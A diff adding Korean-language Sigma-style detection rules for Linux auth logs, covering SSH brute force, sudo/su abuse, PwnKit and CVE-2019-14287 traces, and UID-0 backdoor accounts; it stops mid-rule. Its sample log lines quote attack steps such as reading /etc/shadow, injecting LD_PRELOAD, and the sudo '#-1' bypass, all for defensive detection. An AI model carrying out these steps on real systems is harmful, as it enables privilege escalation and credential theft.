@@ -1,0 +1,868 @@
+# 리눅스 syslog/auth.log 기반 규칙: SSH, sudo/su, 계정 관리, cron, systemd, 커널
+# 직접 작성한 SelS 규칙 (공개 자료: MITRE ATT&CK, 리눅스 man 페이지). 다른 규칙 저장소를 베끼지 않음.
+area: linux
+defaults:
+  logsource: &id003 {product: linux, service: auth}
+  tags: []
+rules:
+- key: lnx-ssh-root-login-external
+  title: 외부 인터넷 주소에서 root 계정으로 SSH 로그인 성공
+  description: 사내 대역이 아닌 주소에서 관리자(root) 계정으로 SSH 접속에 성공했다. 비밀번호가 유출됐거나 무차별 대입에 뚫렸을 수 있다.
+  level: high
+  tags: [attack.initial_access, attack.t1078.003, attack.t1021.004]
+  logsource: &id001 {product: linux, service: sshd}
+  falsepositives: [외부에서 root 로 직접 관리하는 환경(권장하지 않음)]
+  detection:
+    sel: {program: sshd, action: ssh_success, user: root}
+    filter_private:
+      src_ip|cidr: [10.0.0.0/8, 172.16.0.0/12, 192.168.0.0/16, 127.0.0.0/8, '::1/128', 'fc00::/7', 'fe80::/10']
+    condition: sel and not filter_private
+  tests:
+    match:
+    - {syslog: 'Dec  2 10:00:00 web01 sshd[2211]: Accepted password for root from 203.0.113.45 port 51234 ssh2'}
+    - {syslog: 'Dec  2 10:00:00 web01 sshd[2212]: Accepted publickey for root from 198.51.100.7 port 40022 ssh2: ED25519 SHA256:AbCdEf'}
+    nomatch:
+    - {syslog: 'Dec  2 10:00:00 web01 sshd[2213]: Accepted publickey for root from 10.0.0.15 port 40022 ssh2: ED25519 SHA256:AbCdEf'}
+    - {syslog: 'Dec  2 10:00:00 web01 sshd[2214]: Accepted password for alice from 203.0.113.45 port 51234 ssh2'}
+- key: lnx-ssh-root-password-login
+  title: root 계정이 비밀번호로 SSH 로그인
+  description: root 계정이 키가 아닌 비밀번호로 SSH 접속했다. 비밀번호 방식 root 로그인은 무차별 대입 공격의 주 대상이라 막아 두는 것이 좋다.
+  level: medium
+  tags: [attack.initial_access, attack.t1078.003]
+  logsource: *id001
+  falsepositives: [비밀번호 root 로그인을 허용한 내부 서버]
+  detection:
+    sel: {program: sshd, message|startswith: Accepted password for root from}
+    condition: sel
+  tests:
+    match:
+    - {syslog: 'Dec  2 10:00:00 web01 sshd[311]: Accepted password for root from 10.0.0.9 port 60000 ssh2'}
+    nomatch:
+    - {syslog: 'Dec  2 10:00:00 web01 sshd[312]: Accepted publickey for root from 10.0.0.9 port 60000 ssh2: RSA SHA256:xyz'}
+- key: lnx-ssh-service-account-login
+  title: 서비스 전용 계정으로 SSH 로그인 성공
+  description: 웹 서버·DB 같은 프로그램용 계정(www-data, mysql 등)으로 사람이 SSH 접속했다. 이런 계정은 로그인할 일이 없어 침입자의 백도어일 가능성이 크다.
+  level: high
+  tags: [attack.persistence, attack.t1078.003]
+  logsource: *id001
+  detection:
+    sel:
+      program: sshd
+      action: ssh_success
+      user: [www-data, nobody, mysql, postgres, apache, nginx, daemon, bin, sys, games, mail, news, uucp, proxy, list, irc, redis, mongodb, tomcat, jenkins, elasticsearch, oracle]
+    condition: sel
+  tests:
+    match:
+    - {syslog: 'Dec  2 10:00:00 web01 sshd[901]: Accepted password for www-data from 198.51.100.20 port 43000 ssh2'}
+    nomatch:
+    - {syslog: 'Dec  2 10:00:00 web01 sshd[902]: Accepted password for deploy from 198.51.100.20 port 43000 ssh2'}
+- key: lnx-ssh-max-auth-exceeded-root
+  title: root 계정 SSH 인증 시도 횟수 초과
+  description: 한 연결에서 root 비밀번호를 여러 번 틀려 sshd 가 연결을 끊었다. 자동화된 비밀번호 대입 공격의 흔적이다.
+  level: medium
+  tags: [attack.credential_access, attack.t1110.001]
+  logsource: *id001
+  detection:
+    sel: {program: sshd, message|contains: maximum authentication attempts exceeded for root}
+    condition: sel
+  tests:
+    match:
+    - {syslog: 'Dec  2 10:00:00 web01 sshd[77]: error: maximum authentication attempts exceeded for root from 203.0.113.8 port 5555 ssh2 [preauth]'}
+    nomatch:
+    - {syslog: 'Dec  2 10:00:00 web01 sshd[78]: error: maximum authentication attempts exceeded for invalid user test from 203.0.113.8 port 5555 ssh2 [preauth]'}
+- key: lnx-ssh-invalid-default-account
+  title: 장비 기본 계정 이름으로 SSH 접속 시도
+  description: 존재하지 않는 계정 중 공유기·IoT·DB 기본 계정(ubnt, pi, admin, oracle 등)으로 접속을 시도했다. 인터넷 전체를 훑는 자동 공격 도구의 흔적이다.
+  level: low
+  tags: [attack.credential_access, attack.t1110.003]
+  logsource: *id001
+  detection:
+    sel:
+      program: sshd
+      action: ssh_invalid
+      user: [ubnt, pi, admin, oracle, test, user, support, guest, ftpuser, hadoop, postgres, git, vagrant, ansible, centos, ubuntu, debian, administrator]
+    condition: sel
+  tests:
+    match:
+    - {syslog: 'Dec  2 10:00:00 web01 sshd[1001]: Invalid user ubnt from 203.0.113.99 port 38512'}
+    nomatch:
+    - {syslog: 'Dec  2 10:00:00 web01 sshd[1002]: Invalid user jkim2 from 10.0.0.31 port 38512'}
+- key: lnx-ssh-invalid-user-spray
+  title: 한 주소에서 여러 계정 이름으로 SSH 접속 시도
+  description: 같은 주소가 10분 안에 존재하지 않는 계정 이름을 6개 넘게 바꿔 가며 접속을 시도했다. 계정 이름을 맞혀 보는 대입 공격이다.
+  level: medium
+  tags: [attack.credential_access, attack.t1110.003]
+  logsource: *id001
+  detection:
+    sel: {program: sshd, action: ssh_invalid}
+    timeframe: 10m
+    condition: sel | count(user) by src_ip > 6
+  tests:
+    match:
+    - {syslog: 'Dec  2 10:00:00 web01 sshd[1]: Invalid user a1 from 203.0.113.50 port 1000'}
+    nomatch:
+    - {syslog: 'Dec  2 10:00:00 web01 sshd[1]: Failed password for alice from 203.0.113.50 port 1000 ssh2'}
+    match_sequence:
+    - - {syslog: 'Dec  2 10:00:00 web01 sshd[1]: Invalid user u0 from 203.0.113.50 port 1000'}
+      - {syslog: 'Dec  2 10:00:00 web01 sshd[1]: Invalid user u1 from 203.0.113.50 port 1001'}
+      - {syslog: 'Dec  2 10:00:00 web01 sshd[1]: Invalid user u2 from 203.0.113.50 port 1002'}
+      - {syslog: 'Dec  2 10:00:00 web01 sshd[1]: Invalid user u3 from 203.0.113.50 port 1003'}
+      - {syslog: 'Dec  2 10:00:00 web01 sshd[1]: Invalid user u4 from 203.0.113.50 port 1004'}
+      - {syslog: 'Dec  2 10:00:00 web01 sshd[1]: Invalid user u5 from 203.0.113.50 port 1005'}
+      - {syslog: 'Dec  2 10:00:00 web01 sshd[1]: Invalid user u6 from 203.0.113.50 port 1006'}
+    nomatch_sequence:
+    - - {syslog: 'Dec  2 10:00:00 web01 sshd[1]: Invalid user admin from 203.0.113.50 port 1000'}
+      - {syslog: 'Dec  2 10:00:00 web01 sshd[1]: Invalid user admin from 203.0.113.50 port 1001'}
+      - {syslog: 'Dec  2 10:00:00 web01 sshd[1]: Invalid user admin from 203.0.113.50 port 1002'}
+      - {syslog: 'Dec  2 10:00:00 web01 sshd[1]: Invalid user admin from 203.0.113.50 port 1003'}
+      - {syslog: 'Dec  2 10:00:00 web01 sshd[1]: Invalid user admin from 203.0.113.50 port 1004'}
+      - {syslog: 'Dec  2 10:00:00 web01 sshd[1]: Invalid user admin from 203.0.113.50 port 1005'}
+      - {syslog: 'Dec  2 10:00:00 web01 sshd[1]: Invalid user admin from 203.0.113.50 port 1006'}
+      - {syslog: 'Dec  2 10:00:00 web01 sshd[1]: Invalid user admin from 203.0.113.50 port 1007'}
+      - {syslog: 'Dec  2 10:00:00 web01 sshd[1]: Invalid user admin from 203.0.113.50 port 1008'}
+      - {syslog: 'Dec  2 10:00:00 web01 sshd[1]: Invalid user admin from 203.0.113.50 port 1009'}
+- key: lnx-ssh-password-spray-valid-users
+  title: 한 주소에서 여러 실제 계정의 SSH 비밀번호 실패
+  description: 같은 주소가 10분 안에 서로 다른 실제 계정 4개 넘게 비밀번호를 틀렸다. 흔한 비밀번호 하나로 여러 계정을 찔러 보는 스프레이 공격이다.
+  level: high
+  tags: [attack.credential_access, attack.t1110.003]
+  logsource: *id001
+  detection:
+    sel: {program: sshd, action: ssh_fail}
+    filter_invalid: {message|contains: invalid user}
+    timeframe: 10m
+    condition: sel and not filter_invalid | count(user) by src_ip > 4
+  tests:
+    match:
+    - {syslog: 'Dec  2 10:00:00 web01 sshd[1]: Failed password for alice from 203.0.113.60 port 1 ssh2'}
+    nomatch:
+    - {syslog: 'Dec  2 10:00:00 web01 sshd[1]: Failed password for invalid user zz from 203.0.113.60 port 1 ssh2'}
+    match_sequence:
+    - - {syslog: 'Dec  2 10:00:00 web01 sshd[1]: Failed password for alice from 203.0.113.60 port 1 ssh2'}
+      - {syslog: 'Dec  2 10:00:00 web01 sshd[1]: Failed password for bob from 203.0.113.60 port 1 ssh2'}
+      - {syslog: 'Dec  2 10:00:00 web01 sshd[1]: Failed password for carol from 203.0.113.60 port 1 ssh2'}
+      - {syslog: 'Dec  2 10:00:00 web01 sshd[1]: Failed password for dave from 203.0.113.60 port 1 ssh2'}
+      - {syslog: 'Dec  2 10:00:00 web01 sshd[1]: Failed password for erin from 203.0.113.60 port 1 ssh2'}
+      - {syslog: 'Dec  2 10:00:00 web01 sshd[1]: Failed password for frank from 203.0.113.60 port 1 ssh2'}
+    nomatch_sequence:
+    - - {syslog: 'Dec  2 10:00:00 web01 sshd[1]: Failed password for alice from 10.0.0.5 port 1 ssh2'}
+      - {syslog: 'Dec  2 10:00:00 web01 sshd[1]: Failed password for alice from 10.0.0.5 port 1 ssh2'}
+      - {syslog: 'Dec  2 10:00:00 web01 sshd[1]: Failed password for alice from 10.0.0.5 port 1 ssh2'}
+      - {syslog: 'Dec  2 10:00:00 web01 sshd[1]: Failed password for alice from 10.0.0.5 port 1 ssh2'}
+      - {syslog: 'Dec  2 10:00:00 web01 sshd[1]: Failed password for alice from 10.0.0.5 port 1 ssh2'}
+      - {syslog: 'Dec  2 10:00:00 web01 sshd[1]: Failed password for alice from 10.0.0.5 port 1 ssh2'}
+      - {syslog: 'Dec  2 10:00:00 web01 sshd[1]: Failed password for alice from 10.0.0.5 port 1 ssh2'}
+      - {syslog: 'Dec  2 10:00:00 web01 sshd[1]: Failed password for alice from 10.0.0.5 port 1 ssh2'}
+- key: lnx-ssh-legacy-kex-scanner
+  title: 오래된 암호 방식만 제안하는 SSH 접속 (자동 스캐너)
+  description: 접속 상대가 오래된 키 교환 방식만 제안해 연결이 거절됐다. 인터넷 스캐너나 오래된 공격 도구가 흔히 남기는 흔적이다.
+  level: low
+  tags: [attack.reconnaissance, attack.t1595.001]
+  logsource: *id001
+  detection:
+    sel:
+      program: sshd
+      message|contains|all: [Unable to negotiate with, 'Their offer:']
+    sel_old:
+      message|contains: [diffie-hellman-group1-sha1, diffie-hellman-group14-sha1, ssh-dss, 3des-cbc]
+    condition: sel and sel_old
+  tests:
+    match:
+    - {syslog: 'Dec  2 10:00:00 web01 sshd[55]: Unable to negotiate with 203.0.113.70 port 50122: no matching key exchange method found. Their offer: diffie-hellman-group1-sha1 [preauth]'}
+    nomatch:
+    - {syslog: 'Dec  2 10:00:00 web01 sshd[56]: Unable to negotiate with 10.0.0.70 port 50122: no matching host key type found. Their offer: rsa-sha2-512 [preauth]'}
+- key: lnx-ssh-bad-protocol-banner
+  title: SSH 포트에 SSH 가 아닌 데이터 전송
+  description: SSH 포트로 HTTP 요청 같은 엉뚱한 데이터가 들어왔다. 포트 스캐너가 서비스 종류를 알아내려 할 때 생긴다.
+  level: low
+  tags: [attack.reconnaissance, attack.t1595.002]
+  logsource: *id001
+  detection:
+    sel:
+      program: sshd
+      message|contains: [Bad protocol version identification, 'kex_exchange_identification: client sent invalid protocol identifier']
+    condition: sel
+  tests:
+    match:
+    - {syslog: 'Dec  2 10:00:00 web01 sshd[66]: Bad protocol version identification ''GET / HTTP/1.1'' from 203.0.113.71 port 44444'}
+    nomatch:
+    - {syslog: 'Dec  2 10:00:00 web01 sshd[67]: Connection closed by 10.0.0.2 port 44444 [preauth]'}
+- key: lnx-ssh-root-not-allowed
+  title: SSH 설정상 금지된 root 접속 시도
+  description: root 로그인이 금지된 서버에 root 로 접속을 시도했다. 설정은 잘 막고 있지만 누군가 root 를 노리고 있다는 뜻이다.
+  level: low
+  tags: [attack.credential_access, attack.t1110.001]
+  logsource: *id001
+  detection:
+    sel:
+      program: sshd
+      message|contains: [User root from, ROOT LOGIN REFUSED]
+    sel2:
+      message|contains: [not allowed because, ROOT LOGIN REFUSED]
+    condition: sel and sel2
+  tests:
+    match:
+    - {syslog: 'Dec  2 10:00:00 web01 sshd[88]: User root from 203.0.113.80 not allowed because not listed in AllowUsers'}
+    nomatch:
+    - {syslog: 'Dec  2 10:00:00 web01 sshd[89]: User alice from 203.0.113.80 not allowed because not listed in AllowUsers'}
+- key: lnx-ssh-config-reload
+  title: SSH 서버 설정 다시 읽기
+  description: sshd 가 재시작 신호를 받아 설정을 다시 읽었다. 직전에 sshd_config 가 바뀌었다면 root 로그인 허용 같은 변경이 없었는지 확인한다.
+  level: informational
+  tags: [attack.persistence, attack.t1098.004]
+  logsource: *id001
+  falsepositives: [정상적인 설정 변경]
+  detection:
+    sel: {program: sshd, message|startswith: Received SIGHUP; restarting}
+    condition: sel
+  tests:
+    match:
+    - {syslog: 'Dec  2 10:00:00 web01 sshd[700]: Received SIGHUP; restarting.'}
+    nomatch:
+    - {syslog: 'Dec  2 10:00:00 web01 sshd[701]: Server listening on 0.0.0.0 port 22.'}
+- key: lnx-ssh-listen-nonstandard-port
+  title: SSH 서버가 비표준 포트에서 대기 시작
+  description: 'sshd 가 22번이 아닌 포트(예: 2222, 443)에서 접속을 받기 시작했다. 공격자가 몰래 두 번째 SSH 문을 열 때 흔히 쓴다.'
+  level: low
+  tags: [attack.persistence, attack.t1133]
+  logsource: *id001
+  falsepositives: [보안을 위해 포트를 바꾼 서버]
+  detection:
+    sel: {program: sshd, message|startswith: Server listening on}
+    filter: {message|endswith: ' port 22.'}
+    condition: sel and not filter
+  tests:
+    match:
+    - {syslog: 'Dec  2 10:00:00 web01 sshd[800]: Server listening on 0.0.0.0 port 2222.'}
+    nomatch:
+    - {syslog: 'Dec  2 10:00:00 web01 sshd[801]: Server listening on :: port 22.'}
+- key: lnx-ssh-sftp-service-account
+  title: 서비스 계정이 SFTP 로 파일 전송 시작
+  description: 웹·DB 서비스 계정으로 SFTP 세션이 열렸다. 침입자가 웹 서버 계정으로 파일을 빼내거나 올리는 경로일 수 있다.
+  level: medium
+  tags: [attack.exfiltration, attack.t1048]
+  logsource: *id001
+  detection:
+    sel: {program: sshd, message|contains: subsystem request for sftp by user}
+    sel_u:
+      message|endswith: [' user www-data', ' user nobody', ' user mysql', ' user postgres', ' user apache', ' user nginx', ' user daemon', ' user bin', ' user sys', ' user games', ' user
+          mail', ' user news', ' user uucp', ' user proxy', ' user list', ' user irc', ' user redis', ' user mongodb', ' user tomcat', ' user jenkins', ' user elasticsearch', ' user
+          oracle']
+    condition: sel and sel_u
+  tests:
+    match:
+    - {syslog: 'Dec  2 10:00:00 web01 sshd[901]: subsystem request for sftp by user www-data'}
+    nomatch:
+    - {syslog: 'Dec  2 10:00:00 web01 sshd[902]: subsystem request for sftp by user deploy'}
+- key: lnx-sudo-service-account
+  title: 웹·DB 서비스 계정이 sudo 사용
+  description: www-data, mysql 같은 프로그램용 계정이 sudo 로 관리자 권한을 얻으려 했다. 웹 해킹 후 권한 상승을 노리는 전형적인 단계다.
+  level: high
+  tags: [attack.privilege_escalation, attack.t1548.003]
+  logsource: &id002 {product: linux, service: sudo}
+  detection:
+    sel:
+      program: sudo
+      user: [www-data, nobody, mysql, postgres, apache, nginx, daemon, bin, sys, games, mail, news, uucp, proxy, list, irc, redis, mongodb, tomcat, jenkins, elasticsearch, oracle, nginx,
+        httpd]
+    condition: sel
+  tests:
+    match:
+    - {syslog: 'Dec  2 10:00:00 web01 sudo:  www-data : TTY=pts/0 ; PWD=/var/www/html ; USER=root ; COMMAND=list'}
+    - {syslog: 'Dec  2 10:00:00 web01 sudo: www-data : 3 incorrect password attempts ; TTY=unknown ; PWD=/var/www/html ; USER=root ; COMMAND=/bin/bash'}
+    nomatch:
+    - {syslog: 'Dec  2 10:00:00 web01 sudo:  deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx'}
+- key: lnx-sudo-root-shell
+  title: sudo 로 root 셸 열기
+  description: sudo 로 bash/sh 같은 셸이나 su 를 root 권한으로 실행했다(sudo -i, sudo -s, sudo su -). 정상 관리에도 쓰이지만 이후 명령이 sudo 기록에 남지 않는다.
+  level: low
+  tags: [attack.privilege_escalation, attack.t1548.003]
+  logsource: *id002
+  falsepositives: [관리자가 일상적으로 root 셸을 쓰는 환경]
+  detection:
+    sel:
+      program: sudo
+      CommandLine: [/bin/sh, /bin/bash, /bin/dash, /bin/zsh, /bin/ksh, /bin/csh, /bin/tcsh, /bin/fish, /bin/ash, /usr/bin/sh, /usr/bin/bash, /usr/bin/dash, /usr/bin/zsh, /usr/bin/ksh,
+        /usr/bin/csh, /usr/bin/tcsh, /usr/bin/fish, /usr/bin/ash, /bin/su, /usr/bin/su, /bin/su -, /usr/bin/su -, /usr/bin/su - root, /bin/su - root, /usr/bin/su root]
+    condition: sel
+  tests:
+    match:
+    - {syslog: 'Dec  2 10:00:00 web01 sudo:  alice : TTY=pts/0 ; PWD=/home/alice ; USER=root ; COMMAND=/bin/bash'}
+    - {syslog: 'Dec  2 10:00:00 web01 sudo:  alice : TTY=pts/0 ; PWD=/home/alice ; USER=root ; COMMAND=/usr/bin/su -'}
+    nomatch:
+    - {syslog: 'Dec  2 10:00:00 web01 sudo:  alice : TTY=pts/0 ; PWD=/home/alice ; USER=root ; COMMAND=/usr/bin/apt update'}
+    - {syslog: 'Dec  2 10:00:00 web01 sudo:  alice : TTY=pts/0 ; PWD=/home/alice ; USER=root ; COMMAND=/bin/bash /opt/backup/run.sh'}
+- key: lnx-sudo-not-in-sudoers
+  title: sudo 권한이 없는 계정의 sudo 시도
+  description: sudoers 에 없는 계정이 sudo 를 시도했다. 탈취한 일반 계정으로 권한 상승이 가능한지 떠보는 행위일 수 있다.
+  level: medium
+  tags: [attack.privilege_escalation, attack.t1548.003]
+  logsource: *id002
+  falsepositives: [권한 없는 직원의 실수]
+  detection:
+    sel: {program: sudo, message|contains: user NOT in sudoers}
+    condition: sel
+  tests:
+    match:
+    - {syslog: 'Dec  2 10:00:00 web01 sudo:      bob : user NOT in sudoers ; TTY=pts/1 ; PWD=/home/bob ; USER=root ; COMMAND=/bin/cat /etc/shadow'}
+    nomatch:
+    - {syslog: 'Dec  2 10:00:00 web01 sudo:  bob : TTY=pts/0 ; PWD=/home/bob ; USER=root ; COMMAND=/bin/cat /var/log/syslog'}
+- key: lnx-sudo-auth-failures
+  title: sudo 비밀번호 3회 오류
+  description: sudo 비밀번호를 연속으로 틀렸다. 다른 사람이 계정을 차지해 관리자 비밀번호를 맞혀 보는 중일 수 있다.
+  level: low
+  tags: [attack.credential_access, attack.t1110.001]
+  logsource: *id002
+  falsepositives: [비밀번호를 잊은 관리자]
+  detection:
+    sel:
+      program: sudo
+      message|contains: [3 incorrect password attempts]
+    condition: sel
+  tests:
+    match:
+    - {syslog: 'Dec  2 10:00:00 web01 sudo:    alice : 3 incorrect password attempts ; TTY=pts/0 ; PWD=/home/alice ; USER=root ; COMMAND=/usr/bin/id'}
+    nomatch:
+    - {syslog: 'Dec  2 10:00:00 web01 sudo:  alice : TTY=pts/0 ; PWD=/home/alice ; USER=root ; COMMAND=/usr/bin/id'}
+- key: lnx-sudo-ld-preload-env
+  title: sudo 에 LD_PRELOAD 환경변수 전달
+  description: sudo 실행 때 LD_PRELOAD 등 라이브러리 경로 변수를 함께 넘겼다. root 권한 프로그램에 악성 라이브러리를 끼워 넣는 권한 상승 수법이다.
+  level: high
+  tags: [attack.privilege_escalation, attack.t1574.006]
+  logsource: *id002
+  detection:
+    sel:
+      program: sudo
+      message|contains: [ENV=LD_PRELOAD=, ENV=LD_LIBRARY_PATH=, ' LD_PRELOAD=', ENV=LD_AUDIT=]
+    condition: sel
+  tests:
+    match:
+    - {syslog: 'Dec  2 10:00:00 web01 sudo:  alice : TTY=pts/0 ; PWD=/home/alice ; USER=root ; ENV=LD_PRELOAD=/tmp/x.so ; COMMAND=/usr/bin/apache2ctl'}
+    nomatch:
+    - {syslog: 'Dec  2 10:00:00 web01 sudo:  alice : TTY=pts/0 ; PWD=/home/alice ; USER=root ; ENV=LANG=C ; COMMAND=/usr/bin/apache2ctl'}
+- key: lnx-sudo-runas-minus-one
+  title: sudo 사용자 ID -1 우회 시도 (CVE-2019-14287)
+  description: sudo -u#-1 처럼 존재하지 않는 사용자 번호로 실행해 'root 제외' 규칙을 우회하려 했다. 오래된 sudo 취약점 악용 시도다.
+  level: high
+  tags: [attack.privilege_escalation, attack.t1068, cve.2019-14287]
+  logsource: *id002
+  detection:
+    sel:
+      program: sudo
+      message|contains: [USER=#-1, USER=#4294967295]
+    condition: sel
+  tests:
+    match:
+    - {syslog: 'Dec  2 10:00:00 web01 sudo:  alice : TTY=pts/0 ; PWD=/home/alice ; USER=#-1 ; COMMAND=/bin/bash'}
+    nomatch:
+    - {syslog: 'Dec  2 10:00:00 web01 sudo:  alice : TTY=pts/0 ; PWD=/home/alice ; USER=postgres ; COMMAND=/bin/bash'}
+- key: lnx-sudo-exec-from-tmp
+  title: sudo 로 임시 폴더의 프로그램을 root 권한 실행
+  description: /tmp, /dev/shm 같은 누구나 쓸 수 있는 폴더의 파일을 sudo 로 실행했다. 내려받은 공격 도구를 관리자 권한으로 돌리는 흔한 모습이다.
+  level: high
+  tags: [attack.privilege_escalation, attack.t1548.003]
+  logsource: *id002
+  detection:
+    sel:
+      program: sudo
+      Image|startswith: [/tmp/, /dev/shm/, /var/tmp/]
+    condition: sel
+  tests:
+    match:
+    - {syslog: 'Dec  2 10:00:00 web01 sudo:  alice : TTY=pts/0 ; PWD=/home/alice ; USER=root ; COMMAND=/tmp/.x/run -d'}
+    nomatch:
+    - {syslog: 'Dec  2 10:00:00 web01 sudo:  alice : TTY=pts/0 ; PWD=/home/alice ; USER=root ; COMMAND=/usr/local/bin/run -d'}
+- key: lnx-su-by-web-account
+  title: 웹 서버 계정에서 su 로 다른 계정 전환
+  description: www-data 같은 웹 서버 계정에서 su 로 다른 계정 세션을 열었다. 웹셸로 들어온 공격자가 계정을 바꾸는 단계다.
+  level: high
+  tags: [attack.privilege_escalation, attack.t1078.003]
+  logsource: *id003
+  detection:
+    sel:
+      program: su
+      message|contains: [by www-data(, by apache(, by nginx(, by httpd(]
+    condition: sel
+  tests:
+    match:
+    - {syslog: 'Dec  2 10:00:00 web01 su[3001]: pam_unix(su:session): session opened for user root(uid=0) by www-data(uid=33)'}
+    nomatch:
+    - {syslog: 'Dec  2 10:00:00 web01 su[3002]: pam_unix(su:session): session opened for user root(uid=0) by alice(uid=1000)'}
+- key: lnx-su-root-failed
+  title: su 로 root 전환 실패
+  description: su 로 root 가 되려다 비밀번호가 틀렸다. root 비밀번호를 추측하는 시도일 수 있다.
+  level: low
+  tags: [attack.credential_access, attack.t1110.001]
+  logsource: *id003
+  detection:
+    sel:
+      program: su
+      message|contains: [FAILED SU (to root), authentication failure]
+    sel_root:
+      message|contains: [(to root), user=root]
+    condition: sel and sel_root
+  tests:
+    match:
+    - {syslog: 'Dec  2 10:00:00 web01 su[3003]: FAILED SU (to root) bob on pts/1'}
+    - {syslog: 'Dec  2 10:00:00 web01 su[3004]: pam_unix(su:auth): authentication failure; logname=bob uid=1001 euid=0 tty=pts/1 ruser=bob rhost=  user=root'}
+    nomatch:
+    - {syslog: 'Dec  2 10:00:00 web01 su[3005]: (to root) bob on pts/1'}
+    - {syslog: 'Dec  2 10:00:00 web01 su[3006]: FAILED SU (to postgres) bob on pts/1'}
+- key: lnx-pkexec-shell-root
+  title: pkexec 로 root 셸 실행
+  description: pkexec(polkit)으로 root 권한 셸을 띄웠다. 그래픽 환경 밖에서는 드물고 pkexec 권한 상승 취약점 악용 뒤에 흔히 보인다.
+  level: medium
+  tags: [attack.privilege_escalation, attack.t1548]
+  logsource: *id003
+  detection:
+    sel: {program: pkexec, message|contains: '[USER=root]'}
+    sel_sh:
+      message|contains: ['[COMMAND=/bin/sh]', '[COMMAND=/bin/bash]', '[COMMAND=/usr/bin/bash]', '[COMMAND=/usr/bin/sh]', '[COMMAND=/bin/dash]']
+    condition: sel and sel_sh
+  tests:
+    match:
+    - {syslog: 'Dec  2 10:00:00 web01 pkexec[4001]: alice: Executing command [USER=root] [TTY=/dev/pts/0] [CWD=/home/alice] [COMMAND=/bin/bash]'}
+    nomatch:
+    - {syslog: 'Dec  2 10:00:00 web01 pkexec[4002]: alice: Executing command [USER=root] [TTY=unknown] [CWD=/home/alice] [COMMAND=/usr/lib/update-notifier/package-system-locked]'}
+- key: lnx-pkexec-pwnkit-shell-var
+  title: pkexec 취약점(PwnKit) 악용 흔적
+  description: pkexec 이 'SHELL 변수가 /etc/shells 에 없다'는 메시지를 남겼다. CVE-2021-4034(PwnKit) 공개 공격 코드가 실행될 때 남는 특징적인 기록이다.
+  level: high
+  tags: [attack.privilege_escalation, attack.t1068, cve.2021-4034]
+  logsource: *id003
+  detection:
+    sel:
+      program: pkexec
+      message|contains: [The value for the SHELL variable was not found the /etc/shells file, The value for environment variable XAUTHORITY contains suscipious content]
+    condition: sel
+  tests:
+    match:
+    - {syslog: 'Dec  2 10:00:00 web01 pkexec[4003]: alice: The value for the SHELL variable was not found the /etc/shells file [USER=root] [TTY=/dev/pts/0] [CWD=/tmp] [COMMAND=GCONV_PATH=./pwnkit.so:.
+        PATH=GCONV_PATH=. SHELL=pwnkit CHARSET=PWNKIT]'}
+    nomatch:
+    - {syslog: 'Dec  2 10:00:00 web01 pkexec[4004]: alice: Error executing command as another user: Not authorized [USER=root] [TTY=/dev/pts/0] [CWD=/home/alice] [COMMAND=/usr/bin/gparted]'}
+- key: lnx-kernel-null-argv-exec
+  title: 인자 없이(argv 비어 있음) 프로그램 실행
+  description: 커널이 '빈 argv 로 실행됨' 경고를 남겼다. 정상 프로그램은 거의 하지 않고, pkexec(PwnKit) 같은 권한 상승 공격 코드의 특징이다.
+  level: high
+  tags: [attack.privilege_escalation, attack.t1068]
+  logsource: *id003
+  detection:
+    sel: {program: kernel, message|contains: 'with NULL argv: empty string added'}
+    condition: sel
+  tests:
+    match:
+    - {syslog: 'Dec  2 10:00:00 web01 kernel: [12345.678901] process ''exploit'' launched ''/usr/bin/pkexec'' with NULL argv: empty string added'}
+    nomatch:
+    - {syslog: 'Dec  2 10:00:00 web01 kernel: [12345.678901] process ''bash'' (pid 123) exited'}
+- key: lnx-useradd-uid-zero
+  title: UID 0 (root 와 같은 권한) 계정 생성
+  description: 새 계정을 만들면서 사용자 번호를 0으로 줬다. 이름만 다른 두 번째 root 계정으로, 침입자가 숨겨 두는 대표적인 백도어다.
+  level: critical
+  tags: [attack.persistence, attack.t1136.001]
+  logsource: *id003
+  detection:
+    sel:
+      program: [useradd, adduser]
+      message|contains: ['UID=0,', 'UID=0 ']
+    condition: sel
+  tests:
+    match:
+    - {syslog: 'Dec  2 10:00:00 web01 useradd[5001]: new user: name=sysbackup, UID=0, GID=0, home=/root, shell=/bin/bash, from=/dev/pts/0'}
+    nomatch:
+    - {syslog: 'Dec  2 10:00:00 web01 useradd[5002]: new user: name=bob, UID=1002, GID=1002, home=/home/bob, shell=/bin/bash, from=/dev/pts/0'}
+- key: lnx-usermod-uid-zero
+  title: 기존 계정의 UID 를 0 으로 변경
+  description: usermod 로 기존 계정의 사용자 번호를 0으로 바꿨다. 평범한 계정을 몰래 root 로 만드는 백도어 수법이다.
+  level: critical
+  tags: [attack.privilege_escalation, attack.t1098]
+  logsource: *id003
+  detection:
+    sel: {program: usermod, message|contains: UID from, message|endswith: to '0'}
+    condition: sel
+  tests:
+    match:
+    - {syslog: 'Dec  2 10:00:00 web01 usermod[5003]: change user ''bob'' UID from ''1002'' to ''0'''}
+    nomatch:
+    - {syslog: 'Dec  2 10:00:00 web01 usermod[5004]: change user ''bob'' UID from ''1002'' to ''2002'''}
+- key: lnx-useradd-shell-in-tmp-home
+  title: 홈 폴더가 임시 폴더나 시스템 폴더인 계정 생성
+  description: 새 계정의 홈 폴더를 /tmp, /dev/shm, /var/www 등 사람이 쓰지 않는 곳으로 정했다. 백도어 계정을 눈에 띄지 않게 숨기는 방법이다.
+  level: medium
+  tags: [attack.persistence, attack.t1136.001]
+  logsource: *id003
+  detection:
+    sel:
+      program: [useradd, adduser]
+      message|contains: [home=/tmp, home=/dev/shm, home=/var/tmp, home=/var/www, 'home=/root,']
+    sel_shell:
+      message|contains: [shell=/bin/bash, shell=/bin/sh, shell=/bin/zsh, shell=/usr/bin/bash, shell=/usr/bin/zsh]
+    condition: sel and sel_shell
+  tests:
+    match:
+    - {syslog: 'Dec  2 10:00:00 web01 useradd[5005]: new user: name=mysqld, UID=1005, GID=1005, home=/var/tmp/.m, shell=/bin/bash, from=none'}
+    nomatch:
+    - {syslog: 'Dec  2 10:00:00 web01 useradd[5006]: new user: name=mysql, UID=115, GID=120, home=/nonexistent, shell=/bin/false, from=none'}
+- key: lnx-group-add-admin
+  title: 계정을 관리자 그룹(sudo/wheel)에 추가
+  description: 계정이 sudo·wheel·admin 그룹에 들어가 관리자 권한을 얻었다. 승인된 변경인지 확인해야 한다.
+  level: medium
+  tags: [attack.privilege_escalation, attack.t1098]
+  logsource: *id003
+  falsepositives: [신규 관리자 지정]
+  detection:
+    sel_usermod:
+      program: [usermod, gpasswd]
+      group: [sudo, wheel, admin, root]
